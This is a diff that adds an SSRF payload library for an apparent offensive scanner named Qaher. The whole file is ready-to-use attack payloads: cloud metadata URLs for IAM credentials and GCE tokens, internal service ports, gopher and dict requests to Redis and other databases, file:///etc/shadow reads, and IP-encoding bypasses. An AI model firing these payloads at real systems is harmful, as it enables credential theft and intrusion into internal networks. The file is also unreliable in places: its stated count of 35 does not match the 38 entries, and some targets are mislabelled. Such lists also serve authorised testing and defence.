@@ -1,0 +1,62 @@
+# ======================================================
+# SSRF Payloads - Server-Side Request Forgery Library
+# Description: Cloud metadata, internal IPs, DNS rebinding, gopher, file, dict protocol
+# Count: 35 payloads
+# Usage: qaher -target URL -payload payloads/ssrf.txt -type ssrf
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|protocol|target|severity
+
+# ========== Cloud Metadata (5) ==========
+http://169.254.169.254/latest/meta-data/|cloud|aws_meta|critical
+http://169.254.169.254/latest/user-data/|cloud|aws_userdata|critical
+http://169.254.169.254/latest/meta-data/iam/security-credentials/|cloud|aws_iam|critical
+http://169.254.169.254/latest/meta-data/iam/security-credentials/admin/|cloud|aws_admin_creds|critical
+http://169.254.169.254/metadata/instance?api-version=2021-02-01|cloud|azure_meta|critical
+
+# ========== Internal IPs (10) ==========
+http://127.0.0.1:22|internal|ssh|high
+http://127.0.0.1:80|internal|http|high
+http://127.0.0.1:443|internal|https|high
+http://127.0.0.1:3306|internal|mysql|high
+http://127.0.0.1:6379|internal|redis|critical
+http://127.0.0.1:9200|internal|elasticsearch|critical
+http://127.0.0.1:27017|internal|mongodb|high
+http://10.0.0.1:9200|internal|es_internal|critical
+http://172.16.0.1:9200|internal|docker_es|critical
+http://192.168.1.1:80|internal|gateway|high
+
+# ========== DNS Rebinding (3) ==========
+http://7f000001.7f000001.rbndr.us:80|dns_rebind|null|high
+http://spoofed.burpcollaborator.net|dns_rebind|collaborator|high
+http://nSupC0v3r.nip.io|dns_rebind|nip_io|high
+
+# ========== Gopher Protocol (3) ==========
+gopher://127.0.0.1:6379/_*2%0d%0a$4%0d%0aINFO%0d%0a|gopher|redis_info|critical
+gopher://127.0.0.1:6379/_*2%0d%0a$4%0d%0aCONFIG%0d%0a$3%0d%0aGET%0d%0a$4%0d%0Apass%0d%0a|gopher|redis_config|critical
+gopher://127.0.0.1:3306/_|gopher|mysql|critical
+
+# ========== File Protocol (3) ==========
+file:///etc/passwd|file|passwd|critical
+file:///etc/shadow|file|shadow|critical
+file:///c:/windows/win.ini|file|winini|high
+
+# ========== Dict Protocol (3) ==========
+dict://127.0.0.1:6379/info|dict|redis_info|critical
+dict://127.0.0.1:27017/|dict|mongodb|high
+dict://127.0.0.1:11211/stats|dict|memcached|high
+
+# ========== Additional (6) ==========
+http://[::1]:22|ipv6|loopback_ssh|high
+http://[::1]:80|ipv6|loopback_http|high
+http://0.0.0.0:22|bypass|all_interfaces|high
+http://localhost:8080/actuator/health|internal|actuator_health|high
+http://0x7f000001:80|bypass|hex_ip|high
+http://2130706433:80|bypass|decimal_ip|high
+
+# ========== Cloud Providers Extended (5) ==========
+http://172.16.0.1:8080|cloud|gce_metadata|critical
+http://100.100.100.200/latest/meta-data/|cloud|alibaba_meta|critical
+http://metadata.google.internal/computeMetadata/v1/|cloud|gce_metadata_v2|critical
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token|cloud|gce_token|critical
+http://169.254.169.254/hetzner/v1/metadata|cloud|hetzner_meta|critical
